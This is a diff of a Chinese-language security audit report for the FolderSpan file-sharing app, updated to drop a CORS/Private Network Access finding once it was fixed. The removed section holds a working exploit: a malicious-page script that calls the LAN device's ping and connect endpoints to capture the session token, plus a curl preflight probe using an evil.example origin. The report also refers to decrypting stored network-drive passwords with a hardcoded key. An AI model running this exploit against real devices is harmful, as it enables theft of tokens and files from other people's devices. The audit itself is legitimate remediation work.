@@ -8,7 +8,7 @@
 
 | OWASP API / WSTG | 状态 | 最高严重级 | 摘要 |
 |---|---|---|---|
-| API8 安全配置错误 | 存在漏洞 | 高 | 设备 API CORS `*` + PNA；MCP 绑 0.0.0.0 |
+| API8 安全配置错误 | 存在漏洞 | 高 | MCP 绑 0.0.0.0 |
 | 密码学 | 存在漏洞 | 高 | 硬编码 AES 密钥；CBC 无 MAC |
 | API4 资源消耗 | 存在漏洞 | 中 | 设备 connect 最长等待 600s |
 | A01 访问控制 / 路径穿越 | 存在漏洞 | 高 | MCP 敏感路径仅词法匹配 |
@@ -76,77 +76,6 @@ SELECT password, extras FROM NetworkDrive;
 把 `password` 列交给上面的脚本即可得到 SMB/WebDAV/S3 明文口令。
 
 **修复**：删除 `DEFAULT_KEY`；每安装生成随机密钥并放入平台密钥库；网盘口令用 SQLCipher 或 Keystore wrap；改 AES-GCM；IV 用 `SecureRandom`。
-
----
-
-## 漏洞 3：设备 API CORS `*` + Private Network Access（默认无 Access Key）
-
-**ID**：CORS-001  
-**严重级**：高  
-**OWASP API8**  
-**位置**：
-- `core/src/serverRouteMain/kotlin/com/folderspan/routes/RawHttpDispatcherSupport.kt:158-167,288-297`
-- `core/src/serverRouteMain/kotlin/com/folderspan/routes/RawHttpApiDispatcher.kt:57-83`
-- 测试锁定该行为：`RawHttpEncryptedPayloadTest.commonHeadersAllowBrowserDeviceApiCors`
-- Access Key 默认关闭：`FileShareAccessKeyConfig.enabled = false`
-
-所有非 WebRTC 设备 API：
-
-```
-Access-Control-Allow-Origin: *
-Access-Control-Allow-Headers: Accept, Authorization, Content-Type, X-FolderSpan-Key, ...
-Access-Control-Allow-Private-Network: true
-Access-Control-Max-Age: 86400
-```
-
-OPTIONS 预检**不校验 Access Key**（`RawHttpAccessKeyTest.corsPreflightBypassesAccessKeyAndAdvertisesFixedHeader`）。`/ping`、`/api/devices/connect` 无 Bearer。Chrome PNA 要求服务端明确允许私网；这里是主动允许。WebRTC 信令已按私网 Origin 回显，设备 API 却是通配符。
-
-浏览器可读响应体。Token 不在 Cookie，但 **connect 成功后 token 在 protobuf 响应里**，页面脚本能拿走，再带 `Authorization` 打 `/api/files/*`。
-
-### 利用代码（恶意网页 → 局域网设备）
-
-```html
-<script type="module">
-  // 授权本地：把 TARGET 换成你自己的 FolderSpan 局域网地址
-  const TARGET = "https://192.168.1.20:12040";
-
-  async function ping() {
-    const r = await fetch(`${TARGET}/ping`, {
-      method: "POST",
-      headers: {
-        "Content-Type": "application/x-protobuf",
-        "X-FolderSpan-Discovery": "true",
-      },
-      body: window.__PING_BODY, // 用漏洞 1 密钥在本地生成
-    });
-    console.log("cors", [...r.headers.entries()]);
-    return new Uint8Array(await r.arrayBuffer());
-  }
-
-  async function connect(encryptedDeviceBody) {
-    const r = await fetch(`${TARGET}/api/devices/connect`, {
-      method: "POST",
-      headers: { "Content-Type": "application/x-protobuf" },
-      body: encryptedDeviceBody,
-    });
-    // 用户若在 600s 内点批准，响应里会有 token
-    return new Uint8Array(await r.arrayBuffer());
-  }
-
-  ping().then(console.log);
-</script>
-```
-
-```bash
-# 确认 CORS / PNA 头（对本机实例）
-curl -skI -X OPTIONS \
-  -H "Origin: https://evil.example" \
-  -H "Access-Control-Request-Method: POST" \
-  -H "Access-Control-Request-Private-Network: true" \
-  https://127.0.0.1:12040/ping
-```
-
-**修复**：设备 API 与 WebRTC 一样按 Origin 回显，去掉 `*` 和默认 PNA；默认启用 Access Key；connect 不要把 token 交给不可信 Origin。
 
 ---
 
@@ -379,6 +308,7 @@ private const val PASSWORD = "folderspan-device-tls"
 | ShizukuProvider exported | 系统权限 `INTERACT_ACROSS_USERS_FULL` |
 | MainActivity SEND/VIEW | 文件管理器常规入口 |
 | WebRTC CORS | 仅回显私网/loopback Origin |
+| 设备 API CORS | 与信令相同：只回显私网/loopback Origin；PNA 仅在预检要求且 Origin 已放行时返回；公网 Origin 403 且无 ACAO。Access Key 仍为可选 |
 | Access Key 比较 | 启用后走恒定时间 |
 
 **残留硬化点（低）**：`LinkShareHttpHeaderPolicies.isSameOrigin` 只比 host+port，不比 scheme，HTTP 页面可对同端口 HTTPS 带凭证发 CORS（需混合内容/用户接受证书）。分享 CSP 对 `mitm.html` 放了 `unsafe-inline`。`style-src 'unsafe-inline'` 全局存在。
@@ -388,9 +318,8 @@ private const val PASSWORD = "folderspan-device-tls"
 ## 优先修复顺序
 
 1. 删除硬编码 `DEFAULT_KEY`，发现/存储改独立密钥与 AEAD。
-2. 设备 API 收紧 CORS，默认开 Access Key。
-3. MCP 代理绑 loopback；修 `127.` 前缀；本地 files 对真实路径再跑敏感策略，拒绝 `/proc` 与中间符号链接。
-4. Android 网络安全配置与备份；桌面/iOS 会话进密钥库。
-5. 轮换并移出 `server/keystore.p12`；设备 PKCS12 口令随机化。
+2. MCP 代理绑 loopback；修 `127.` 前缀；本地 files 对真实路径再跑敏感策略，拒绝 `/proc` 与中间符号链接。
+3. Android 网络安全配置与备份；桌面/iOS 会话进密钥库。
+4. 轮换并移出 `server/keystore.p12`；设备 PKCS12 口令随机化。
 
-链接分享口令限速、`/static/` 路径穿越，以及设备发现按握手证书钉扎已修复。需要的话可按上述顺序继续提修复 PR。
+链接分享口令限速、`/static/` 路径穿越、设备发现握手钉扎，以及设备 API CORS 已修复。需要的话可按上述顺序继续提修复 PR。
